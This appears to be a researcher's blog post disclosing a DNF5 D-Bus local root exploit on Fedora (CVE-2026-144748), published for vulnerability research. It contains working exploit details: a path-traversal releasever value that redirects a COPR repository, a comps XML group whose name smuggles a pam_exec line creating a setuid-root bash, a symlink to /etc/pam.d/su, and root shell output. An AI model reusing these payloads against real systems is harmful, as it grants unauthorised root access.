@@ -1,0 +1,157 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="google-site-verification" content="B_-ZMaSKIKALjwlncbeuol3oMAFud2aTqj2W2kJ8FlY">
+
+  <meta name="robots" content="index, follow">
+
+  <meta name="description" content="DNF5 was perfectly happy to use a package group ID as a filesystem path.">
+  <title>Root via DNF5 without installing a single package: CVE-2026-144748</title>
+  <link rel="canonical" href="https://asimuntis.github.io/posts/fedora-dnf5daemon-root-file-write/">
+
+  <link rel="stylesheet" href="/css/site.min.d86d48b65091dc3068ea54e30dba7929162329ee6044f4cfd8f7ae21c92dda27.css" integrity="sha256-2G1ItlCR3DBo6lTjDbp5KRYjKe5gRPTP2PeuIckt2ic=">
+</head>
+<body>
+
+  <header class="site-head">
+    <nav aria-label="Primary">[ <a href="/">home</a> ]</nav>
+  </header>
+
+
+  <main>
+
+  <article class="post">
+    <header>
+
+      <h1>Root via DNF5 without installing a single package: <span class="cve-id">CVE-2026-144748</span></h1>
+      <p class="meta"><time datetime="2026-12-22">2026-12-22</time></p>
+
+      <p class="tags"><a href="/tags/linux/">linux</a> / <a href="/tags/dnf5/">dnf5</a> / <a href="/tags/dbus/">dbus</a> / <a href="/tags/polkit/">polkit</a> / <a href="/tags/copr/">copr</a> / <a href="/tags/fedora/">fedora</a> / <a href="/tags/lpe/">lpe</a> / <a href="/tags/cve-2026-144748/">cve-2026-144748</a></p>
+
+    </header>
+    <div class="content">
+
+
+      <img class="distro-lead" src="/img/distros/fedora.svg" alt="Fedora logo" width="56" height="56">
+
+      <p>After finding the <a href="https://asimuntis.github.io/posts/fedora-dnf5daemon-root-file-read/">DNF5 arbitrary file read</a>, I kept poking around the D-Bus API. Most of
+it was boring. I was a bit curious about what would happen if I set both
+<code>downloadonly=true</code> and <code>offline=true</code>. What exactly is there to do
+offline if I&rsquo;m only downloading packages?</p>
+<p>Nothing was installed, but DNF5 still wrote the selected comps group to disk as
+root. Comps is just DNF&rsquo;s XML for package groups.</p>
+<p>What caught my eye was how it chose the filename. ;))</p>
+<p>This was Fedora 44 Workstation, DNF5 5.4.8.0, SELinux enforcing.
+I needed third-party repos enabled for my PoC, but the bug itself was there on a
+default install too.</p>
+<p>Red Hat confirmed Fedora 44 and 45 are affected. This became
+<a href="https://access.redhat.com/security/cve/cve-2026-144748">CVE-2026-144748</a>.</p>
+<h2 id="download-only-apparently">Download only&hellip; apparently</h2>
+<p>Both flags show up in
+<a href="https://github.com/rpm-software-management/dnf5/blob/1b2de4bdc2f25a6de2884fb2cf81f80a8ce2a567/dnf5daemon-server/services/goal/goal.cpp#L390-L420"><code>Goal.do_transaction()</code></a>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span><span style="color:#ff7b72">bool</span> downloadonly <span style="color:#ff7b72;font-weight:bold">=</span>
+</span></span><span style="display:flex;"><span>    dnfdaemon<span style="color:#ff7b72;font-weight:bold">::</span>key_value_map_get<span style="color:#ff7b72;font-weight:bold">&lt;</span><span style="color:#ff7b72">bool</span><span style="color:#ff7b72;font-weight:bold">&gt;</span>(options, <span style="color:#a5d6ff">&#34;downloadonly&#34;</span>, false);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72">if</span> (<span style="color:#ff7b72;font-weight:bold">!</span>downloadonly <span style="color:#ff7b72;font-weight:bold">&amp;&amp;</span> <span style="color:#ff7b72;font-weight:bold">!</span>session.check_authorization(
+</span></span><span style="display:flex;"><span>        is_transaction_trusted(transaction)
+</span></span><span style="display:flex;"><span>            <span style="color:#ff7b72;font-weight:bold">?</span> dnfdaemon<span style="color:#ff7b72;font-weight:bold">::</span><span style="color:#79c0ff;font-weight:bold">POLKIT_EXECUTE_RPM_TRUSTED_TRANSACTION</span>
+</span></span><span style="display:flex;"><span>            : dnfdaemon<span style="color:#ff7b72;font-weight:bold">::</span>POLKIT_EXECUTE_RPM_TRANSACTION,
+</span></span><span style="display:flex;"><span>        call.getSender(), interactive)) {
+</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72">throw</span> std<span style="color:#ff7b72;font-weight:bold">::</span>runtime_error(<span style="color:#a5d6ff">&#34;Not authorized&#34;</span>);
+</span></span><span style="display:flex;"><span>}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">// ...
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72">bool</span> offline <span style="color:#ff7b72;font-weight:bold">=</span> dnfdaemon<span style="color:#ff7b72;font-weight:bold">::</span>key_value_map_get<span style="color:#ff7b72;font-weight:bold">&lt;</span><span style="color:#ff7b72">bool</span><span style="color:#ff7b72;font-weight:bold">&gt;</span>(options, <span style="color:#a5d6ff">&#34;offline&#34;</span>, false);
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72">if</span> (offline)
+</span></span><span style="display:flex;"><span>    session.store_transaction_offline(downloadonly);
+</span></span></code></pre></div><p>With <code>downloadonly=true</code>, DNF5 skips that polkit check. So far so good, I&rsquo;m only
+downloading packages. A few lines down, there&rsquo;s <code>offline=true</code> again.</p>
+<p>I followed that into
+<a href="https://github.com/rpm-software-management/dnf5/blob/1b2de4bdc2f25a6de2884fb2cf81f80a8ce2a567/dnf5daemon-server/session.cpp#L358-L413"><code>Session::store_transaction_offline()</code></a>.
+It downloads and tests the transaction, then saves the comps data:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span><span style="color:#ff7b72">const</span> <span style="color:#ff7b72">auto</span> <span style="color:#ff7b72;font-weight:bold">&amp;</span> comps_location <span style="color:#ff7b72;font-weight:bold">=</span> offline_destdir <span style="color:#ff7b72;font-weight:bold">/</span> <span style="color:#a5d6ff">&#34;comps&#34;</span>;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>transaction<span style="color:#ff7b72;font-weight:bold">-&gt;</span>store_comps(comps_location);
+</span></span></code></pre></div><h2 id="the-group-id-is-a-pathname">The group ID is a pathname</h2>
+<p>Then I looked at how it picked the filename:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span>std<span style="color:#ff7b72;font-weight:bold">::</span>filesystem<span style="color:#ff7b72;font-weight:bold">::</span>path build_comps_xml_path(std<span style="color:#ff7b72;font-weight:bold">::</span>filesystem<span style="color:#ff7b72;font-weight:bold">::</span>path path, <span style="color:#ff7b72">const</span> std<span style="color:#ff7b72;font-weight:bold">::</span>string <span style="color:#ff7b72;font-weight:bold">&amp;</span> id) {
+</span></span><span style="display:flex;"><span>    path <span style="color:#ff7b72;font-weight:bold">=</span> path <span style="color:#ff7b72;font-weight:bold">/</span> id;
+</span></span><span style="display:flex;"><span>    path.replace_extension(<span style="color:#a5d6ff">&#34;xml&#34;</span>);
+</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72">return</span> path;
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p>The helper is in
+<a href="https://github.com/rpm-software-management/dnf5/blob/1b2de4bdc2f25a6de2884fb2cf81f80a8ce2a567/libdnf5/base/transaction.cpp#L104-L108"><code>libdnf5/base/transaction.cpp:104-108</code></a>.
+<a href="https://github.com/rpm-software-management/dnf5/blob/1b2de4bdc2f25a6de2884fb2cf81f80a8ce2a567/libdnf5/base/transaction.cpp#L1788-L1806"><code>store_comps()</code></a>
+just hands it the group ID.</p>
+<p>Give it an absolute ID and <code>std::filesystem::path</code> drops everything on the left.
+This ID:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/home/poc/dnf-comps-link
+</span></span></code></pre></div><p>becomes:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/home/poc/dnf-comps-link.xml
+</span></span></code></pre></div><p>That path was in my home, so I put a symlink there. For the first test I pointed
+it at a harmless file in my home directory. Sure enough, root wrote the XML
+there.</p>
+<p>I ended up pointing it here:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/home/poc/dnf-comps-link.xml -&gt; /etc/pam.d/su
+</span></span></code></pre></div><h2 id="borrowing-the-pycharm-copr">Borrowing the PyCharm COPR</h2>
+<p>Okay, so I could pick the filename. How much control did I have over the XML
+itself?</p>
+<p><a href="https://docs.copr.fedorainfracloud.org/">COPR</a> is Fedora&rsquo;s public build service,
+where each project gets its own DNF repository. On Fedora 44 Workstation,
+enabling third-party repos also enabled the bundled PyCharm COPR repository.</p>
+<p>I never actually installed PyCharm.</p>
+<p>The session let me set <code>releasever</code>.
+<a href="https://github.com/rpm-software-management/dnf5/blob/1b2de4bdc2f25a6de2884fb2cf81f80a8ce2a567/dnf5daemon-server/session.cpp#L131-L143"><code>session.cpp:131-143</code></a>
+copies it into libdnf5&rsquo;s repository variables:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span><span style="color:#ff7b72">if</span> (session_configuration.find(<span style="color:#a5d6ff">&#34;releasever&#34;</span>) <span style="color:#ff7b72;font-weight:bold">!=</span> session_configuration.end()) {
+</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72">auto</span> releasever <span style="color:#ff7b72;font-weight:bold">=</span> session_configuration_value<span style="color:#ff7b72;font-weight:bold">&lt;</span>std<span style="color:#ff7b72;font-weight:bold">::</span>string<span style="color:#ff7b72;font-weight:bold">&gt;</span>(<span style="color:#a5d6ff">&#34;releasever&#34;</span>);
+</span></span><span style="display:flex;"><span>    base<span style="color:#ff7b72;font-weight:bold">-&gt;</span>get_vars()<span style="color:#ff7b72;font-weight:bold">-&gt;</span>set(<span style="color:#a5d6ff">&#34;releasever&#34;</span>, releasever);
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p>The enabled PyCharm repository used it here:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>https://download.copr.fedorainfracloud.org/results/phracek/PyCharm/fedora-$releasever-$basearch/
+</span></span></code></pre></div><p>I gave the session a <code>releasever</code> that looks like this:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>44&amp;x=/../../../asimuntis/dnf-comps-pam-manual-20261026/fedora-44
+</span></span></code></pre></div><p>The path traversal walked out of PyCharm and into my COPR project. DNF5 still
+thought it was using the PyCharm repo and happily loaded my comps.</p>
+<p><code>gpgcheck=1</code> didn&rsquo;t help here. That checks RPMs. <code>repo_gpgcheck</code> was off, and
+all I needed was the comps metadata.</p>
+<p>Getting custom comps onto COPR was probably the most annoying part of this whole
+thing. New Pulp projects
+accepted my <code>comps.xml</code> but left it out of <code>repomd.xml</code>. I forked an older
+project, kept the old backend, and this time the metadata showed up. The payload is
+still in my public COPR project:
+<a href="https://download.copr.fedorainfracloud.org/results/asimuntis/dnf-comps-pam-manual-20261026/fedora-44-x86_64/">asimuntis/dnf-comps-pam-manual-20261026</a>.</p>
+<p>My group didn&rsquo;t install anything, which was fine by me. I was only interested in
+its ID and name anyway:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-xml" data-lang="xml"><span style="display:flex;"><span><span style="color:#7ee787">&lt;group&gt;</span>
+</span></span><span style="display:flex;"><span>  <span style="color:#7ee787">&lt;id&gt;</span>/home/poc/dnf-comps-link<span style="color:#7ee787">&lt;/id&gt;</span>
+</span></span><span style="display:flex;"><span>  <span style="color:#7ee787">&lt;name&gt;</span>adamm
+</span></span><span style="display:flex;"><span>auth optional pam_exec.so seteuid /usr/bin/install -o root -g root -m 4755 /bin/bash /home/poc/.dnf-root
+</span></span><span style="display:flex;"><span>#<span style="color:#7ee787">&lt;/name&gt;</span>
+</span></span><span style="display:flex;"><span>  <span style="color:#7ee787">&lt;packagelist/&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#7ee787">&lt;/group&gt;</span>
+</span></span></code></pre></div><h2 id="xml-to-pam">XML to PAM</h2>
+<p>My first shell used <code>/etc/cron.d</code>. Cronie skipped the XML junk and accepted a
+cron line I put in the group name. I got tired of waiting for the next minute. PAM was nicer.</p>
+<p>The group name landed inside DNF5’s XML. Most of the XML was garbage to PAM, but
+<a href="https://github.com/linux-pam/linux-pam/blob/fe03a10115c082a8486ccbab7462139d7e4bb067/libpam/pam_handlers.c#L71-L162"><code>pam_handlers.c</code></a>
+kept parsing until it hit my valid <code>auth optional</code> line. <code>pam_exec</code> ran my command
+before <code>su</code> failed.</p>
+<h2 id="getting-root">Getting root</h2>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-console" data-lang="console"><span style="display:flex;"><span><span style="color:#8b949e">$</span> python3 poc.py asimuntis/dnf-comps-pam-manual-20261026
+</span></span><span style="display:flex;"><span><span style="color:#8b949e">bash-5.3# id
+</span></span></span><span style="display:flex;"><span><span style="color:#8b949e">uid=1001(poc) gid=1001(poc) euid=0(root) groups=1001(poc) context=unconfined_u:unconfined_r:unconfined_t:s0-s0:c0.c1023
+</span></span></span><span style="display:flex;"><span><span style="color:#8b949e">bash-5.3# whoami
+</span></span></span><span style="display:flex;"><span><span style="color:#8b949e">root
+</span></span></span></code></pre></div>
+    </div>
+  </article>
+
+  </main>
+
+  <footer><a href="https://x.com/adamsimuntis">adamm</a> · <a href="https://keys.openpgp.org/vks/v1/by-fingerprint/1A0B81CA0A51943E21888D4DAD129DEF055AE3F6" type="application/pgp-keys" title="OpenPGP fingerprint: 1A0B 81CA 0A51 943E 2188 8D4D AD12 9DEF 055A E3F6" aria-label="Download Adam Simuntis's OpenPGP public key">PGP AD129DEF055AE3F6</a></footer>
+</body>
+</html>
